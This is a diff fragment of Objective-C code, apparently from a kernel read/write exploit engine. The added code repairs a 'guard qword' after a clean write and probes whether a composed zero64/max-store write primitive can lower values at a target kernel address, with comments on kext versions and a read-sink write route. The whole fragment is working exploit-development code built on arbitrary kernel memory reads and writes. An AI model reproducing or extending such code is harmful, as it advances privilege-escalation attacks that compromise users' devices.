+    if (guardWord != 0 && _sinkZeroIssued) {
+        const uint64_t guardValue = originalWords[wordCount - 1];
+        uint64_t guardObserved = 0;
+        NSError *guardError = nil;
+        [self emit:[NSString stringWithFormat:
+            @"CLEAN_WRITE PROGRESS phase=guard pointer=%@ value=%@ elapsed_ms=%llu",
+            Hex64(guardWord), Hex64(guardValue),
+            ElapsedMilliseconds(cleanWriteStart)]];
+        if (![self write64ExactAtAddress:guardWord value:guardValue
+                                   error:&guardError] ||
+            ![self read64AtAddress:guardWord value:&guardObserved
+                             error:&guardError] ||
+            guardObserved != guardValue) {
+            return [self fail:[NSString stringWithFormat:
+                @"clean write could not repair the lowering's guard qword at "
+                @"%@ (wanted %@, read %@): %@", Hex64(guardWord),
+                Hex64(guardValue), Hex64(guardObserved),
+                guardError.localizedDescription ?: @"mismatch"]
+                             code:76 error:error];
+        }
     }
     NSString *writeRoute = UsesComposedExactWrite(_profile) ?
         ComposedExactWriteRoute(_profile) : @"direct_exact";
@@ -6335,6 +7138,86 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             @"KRW PROOF PASS mode=read-only total_ms=%llu",
             ElapsedMilliseconds(proofStart)]];
         return YES;
+    }
+
+    // THE ZERO CARRIER IS PROBED BEFORE THE PROOF SPENDS SIX MINUTES ON IT.
+    // Every write this engine issues is composed: zero64 clears the target and
+    // the max carrier raises it to the requested value, because the max store
+    // is *p = max(*p, v) and cannot lower.  So a zero64 that does not store
+    // makes every lowering write a silent no-op -- the forward half of the
+    // proof still passes, because its targets start at zero and max alone
+    // produces the value, and only the restore fails, eight minutes in.  One
+    // raise and two reads settle it here instead.  The probe uses the third
+    // qword of the proof envelope: the proof reads all 0x18 bytes but writes
+    // only the thirteen at +3, so qword 2 is the one slot in reach that
+    // nothing else depends on, and a probe that passes leaves it zero again.
+    {
+        const uint64_t probeTarget = envelopeAddress + 0x10;
+        uint64_t probeBefore = 0, probeRaised = 0, probeCleared = 0;
+        NSError *probeError = nil;
+        if (![self publicReadAtAddress:probeTarget output:&probeBefore
+                                  size:sizeof(probeBefore) error:&probeError]) {
+            return [self fail:[NSString stringWithFormat:
+                @"zero-carrier probe baseline read failed: %@",
+                probeError.localizedDescription ?: @"unknown"]
+                             code:82 error:error];
+        }
+        if (probeBefore >= kZeroProbeMagic) {
+            [self emit:[NSString stringWithFormat:
+                @"ZERO_PROBE INCONCLUSIVE target=%@ before=%@ -- already at or "
+                @"above the magic, so the raise would be a no-op",
+                Hex64(probeTarget), Hex64(probeBefore)]];
+        } else if (![self write64MaxAtAddress:probeTarget value:kZeroProbeMagic
+                                        error:&probeError] ||
+                   ![self publicReadAtAddress:probeTarget output:&probeRaised
+                                         size:sizeof(probeRaised)
+                                        error:&probeError]) {
+            return [self fail:[NSString stringWithFormat:
+                @"zero-carrier probe raise failed: %@",
+                probeError.localizedDescription ?: @"unknown"]
+                             code:82 error:error];
+        } else if (probeRaised != kZeroProbeMagic) {
+            return [self fail:[NSString stringWithFormat:
+                @"zero-carrier probe could not raise %@: read back %@ not %@",
+                Hex64(probeTarget), Hex64(probeRaised), Hex64(kZeroProbeMagic)]
+                             code:82 error:error];
+        } else if (!(_profile->zeroViaReadSinkBias != 0 ?
+                         [self zero64ViaReadSinkAtAddress:probeTarget
+                                                    error:&probeError] :
+                         [self zero64AtAddress:probeTarget
+                                         error:&probeError]) ||
+                   ![self publicReadAtAddress:probeTarget output:&probeCleared
+                                         size:sizeof(probeCleared)
+                                        error:&probeError]) {
+            return [self fail:[NSString stringWithFormat:
+                @"zero-carrier probe clear failed: %@",
+                probeError.localizedDescription ?: @"unknown"]
+                             code:82 error:error];
+        } else {
+            const BOOL lowers = probeCleared == 0;
+            [self emit:[NSString stringWithFormat:
+                @"ZERO_PROBE verdict=%@ route=%@ target=%@ before=%@ "
+                @"raised=%@ cleared=%@",
+                lowers ? @"LOWERS" : @"NO-LOWER",
+                _profile->zeroViaReadSinkBias != 0 ? @"read_sink" : @"native",
+                Hex64(probeTarget),
+                Hex64(probeBefore), Hex64(probeRaised), Hex64(probeCleared)]];
+            _zeroCarrierConfirmed = lowers;
+            if (!lowers) {
+                return [self fail:[NSString stringWithFormat:
+                    @"%@ zero carrier does not store on this build: %@ was "
+                    @"raised to %@ and the clear left it there, so no write "
+                    @"that has to lower can land. The max carrier only raises, "
+                    @"so the composed route needs a working clear. The native "
+                    @"carrier's plane pair 105/106 is correct on both kexts and "
+                    @"its store is not reached on 10.19.6, so repairing it from "
+                    @"an HWX is not possible; the read sink's own "
+                    @"str xzr,[sink,#0xa0] is the route that can lower here.",
+                    _profile->zeroViaReadSinkBias != 0 ? @"read-sink" :
+                        @"native", Hex64(probeTarget),
+                    Hex64(kZeroProbeMagic)] code:82 error:error];
+            }
+        }
     }
 
     uint8_t baseline[24] = {0};
